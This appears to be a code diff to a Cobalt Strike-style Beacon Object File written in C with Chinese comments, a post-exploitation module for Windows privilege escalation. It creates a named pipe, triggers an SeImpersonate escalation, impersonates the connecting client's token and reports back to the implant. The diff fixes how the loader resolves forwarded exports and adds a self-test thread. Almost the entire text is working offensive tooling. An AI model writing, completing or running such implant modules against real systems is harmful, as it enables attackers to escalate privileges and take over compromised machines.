@@ -46,8 +46,12 @@ DECLSPEC_IMPORT BOOL  BeaconUseToken(HANDLE token);
 // ---- 动态解析的 Win32（BOF 惯例：DLL$Func，加载器用 LoadLibraryA + 哈希找符号）----
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateNamedPipeA(LPCSTR, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, LPSECURITY_ATTRIBUTES);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$ConnectNamedPipe(HANDLE, LPOVERLAPPED);
-DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$ImpersonateNamedPipeClient(HANDLE);
-DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$RevertToSelf(void);
+/* ImpersonateNamedPipeClient / RevertToSelf 在 kernel32 里是**转发导出**（-> kernelbase），
+   本项目 bof_loader 的 GetSymbolAddress 转发路径解析不出来（会报 BOF_ERROR_SYMBOL）。
+   直接引用 KERNELBASE 的非转发导出，走普通 `$ 解析即可。 */
+DECLSPEC_IMPORT BOOL   WINAPI KERNELBASE$ImpersonateNamedPipeClient(HANDLE);
+DECLSPEC_IMPORT BOOL   WINAPI KERNELBASE$RevertToSelf(void);
+
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateFileA(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$WriteFile(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERLAPPED);
 DECLSPEC_IMPORT BOOL   WINAPI KERNEL32$CloseHandle(HANDLE);
@@ -56,6 +60,7 @@ DECLSPEC_IMPORT DWORD  WINAPI KERNEL32$GetLastError(void);
 DECLSPEC_IMPORT HANDLE WINAPI KERNEL32$CreateThread(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
 DECLSPEC_IMPORT DWORD  WINAPI KERNEL32$WaitForSingleObject(HANDLE, DWORD);
 DECLSPEC_IMPORT DWORD  WINAPI KERNEL32$GetCurrentProcessId(void);
+DECLSPEC_IMPORT void   WINAPI KERNEL32$Sleep(DWORD);
 DECLSPEC_IMPORT HMODULE WINAPI KERNEL32$LoadLibraryA(LPCSTR);
 DECLSPEC_IMPORT FARPROC WINAPI KERNEL32$GetProcAddress(HMODULE, LPCSTR);
 
@@ -161,6 +166,19 @@ static BOOL TriggerSeImpersonate(int mode)
     return FALSE;
 }
 
+static DWORD WINAPI SelfTestThread(LPVOID param)
+{
+    KERNEL32$Sleep(150);
+    HANDLE h = KERNEL32$CreateFileA(g_pipeName, GENERIC_READ | GENERIC_WRITE, 0, NULL,
+                                    OPEN_EXISTING, 0, NULL);
+    if (h != INVALID_HANDLE_VALUE) {
+        DWORD w = 0;
+        KERNEL32$WriteFile(h, "x", 1, &w, NULL);
+        KERNEL32$CloseHandle(h);
+    }
+    return 0;
+}
+
 void go(char* args, int len)
 {
     datap parser;
@@ -186,20 +204,26 @@ void go(char* args, int len)
         return;
     }
 
-    if (!TriggerSeImpersonate(mode)) {
+    HANDLE hSelfThread = NULL;
+    if (mode == 0)
+        hSelfThread = KERNEL32$CreateThread(NULL, 0, SelfTestThread, NULL, 0, NULL);
+    else if (!TriggerSeImpersonate(mode)) {
         BeaconPrintf(CALLBACK_ERROR, "trigger failed\n");
         KERNEL32$CloseHandle(g_pipe);
         return;
     }
 
-    // 等触发端连上来
-    if (!KERNEL32$ConnectNamedPipe(g_pipe, NULL) && KERNEL32$GetLastError() != ERROR_PIPE_CONNECTED) {
-        BeaconPrintf(CALLBACK_ERROR, "ConnectNamedPipe failed (%lu)\n", KERNEL32$GetLastError());
-        KERNEL32$CloseHandle(g_pipe);
-        return;
+    // 等触发端连上来（ERROR_PIPE_CONNECTED=535 / ERROR_NO_DATA=232 都算已连上）
+    if (!KERNEL32$ConnectNamedPipe(g_pipe, NULL)) {
+        DWORD e = KERNEL32$GetLastError();
+        if (e != ERROR_PIPE_CONNECTED && e != ERROR_NO_DATA) {
+            BeaconPrintf(CALLBACK_ERROR, "ConnectNamedPipe failed (%lu)\n", e);
+            KERNEL32$CloseHandle(g_pipe);
+            return;
+        }
     }
 
-    if (!KERNEL32$ImpersonateNamedPipeClient(g_pipe)) {
+    if (!KERNELBASE$ImpersonateNamedPipeClient(g_pipe)) {
         BeaconPrintf(CALLBACK_ERROR, "ImpersonateNamedPipeClient failed (%lu)\n", KERNEL32$GetLastError());
         KERNEL32$CloseHandle(g_pipe);
         return;
@@ -238,7 +262,7 @@ void go(char* args, int len)
         BeaconPrintf(CALLBACK_ERROR, "OpenProcessToken failed (%lu)\n", KERNEL32$GetLastError());
     }
 
-    KERNEL32$RevertToSelf();
+    KERNELBASE$RevertToSelf();
     if (hImp)  KERNEL32$CloseHandle(hImp);
     if (hPrim) KERNEL32$CloseHandle(hPrim);
     KERNEL32$CloseHandle(g_pipe);
